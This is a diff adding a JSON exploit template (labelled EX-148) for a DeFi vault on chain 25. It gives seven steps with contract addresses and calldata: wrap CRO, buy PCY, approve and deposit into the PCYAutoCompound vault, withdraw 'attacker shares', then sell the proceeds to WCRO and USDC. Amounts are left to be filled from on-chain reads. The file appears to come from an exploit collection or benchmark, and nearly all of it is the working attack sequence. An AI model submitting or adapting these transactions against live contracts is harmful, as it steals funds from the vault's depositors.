@@ -1,0 +1,59 @@
+{
+  "ex_id": "EX-148",
+  "chainId": 25,
+  "note": "Template calldata; replace dynamic amounts from dry-run/on-chain reads. Vault deposit/withdraw EOA-only (msg.sender==tx.origin, no contract).",
+  "steps": [
+    {
+      "step": 1,
+      "action": "Wrap CRO to WCRO (native value = CAPITAL_WEI)",
+      "to": "0x5C7F8A570d578ED84E63fdFA7b1eE72dEae1AE23",
+      "value": "CAPITAL_WEI",
+      "data": "0xd0e30db0",
+      "note": "WCRO.deposit(); optional if already holding WCRO"
+    },
+    {
+      "step": 2,
+      "action": "ProcyonPair(WCRO/PCY).swap(0, pcyBought, SENDER, \"\")",
+      "to": "0xFa7Eb59bf6c92796d897e6C252BD6a2a862A408b",
+      "value": "0",
+      "note": "First transfer WCRO amount to pair; pcyBought = getAmountOut(capital,reserveWCRO,reservePCY)"
+    },
+    {
+      "step": 3,
+      "action": "PCY.approve(vault, max)",
+      "to": "0xAd421C4F5F091f597361080d47B6F44ED44F155a",
+      "value": "0",
+      "data": "0x095ea7b300000000000000000000000063a3f0a1dc1944ffa8c8fa7cc1f9fb212ce69e9dffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffffff"
+    },
+    {
+      "step": 4,
+      "action": "PCYAutoCompound.deposit(amount=pcyBought)",
+      "to": "0x63A3F0a1DC1944FfA8C8fA7cc1F9fb212ce69E9D",
+      "value": "0",
+      "data_selector": "0xb6b55f250000000000000000000000000000000000000000000000000000000000000000",
+      "note": "Replace zero amount with purchased PCY amount"
+    },
+    {
+      "step": 5,
+      "action": "PCYAutoCompound.withdraw(shares)",
+      "to": "0x63A3F0a1DC1944FfA8C8fA7cc1F9fb212ce69E9D",
+      "value": "0",
+      "data_selector": "0x2e1a7d4d0000000000000000000000000000000000000000000000000000000000000000",
+      "note": "Replace zero shares with attacker shares from userInfo(SENDER)"
+    },
+    {
+      "step": 6,
+      "action": "ProcyonPair(WCRO/PCY).swap(wcroOut,0,SENDER,\"\")",
+      "to": "0xFa7Eb59bf6c92796d897e6C252BD6a2a862A408b",
+      "value": "0",
+      "note": "Sell splitBps of PCY received; pcyToA = splitBps * pcyReceived / 10000"
+    },
+    {
+      "step": 7,
+      "action": "ProcyonPair(PCY/USDC).swap(0,usdcOut,SENDER,\"\")",
+      "to": "0xf0AE7f424d0ef955C38B613df5cadB2A64288E6A",
+      "value": "0",
+      "note": "Sell remaining PCY to USDC"
+    }
+  ]
+}
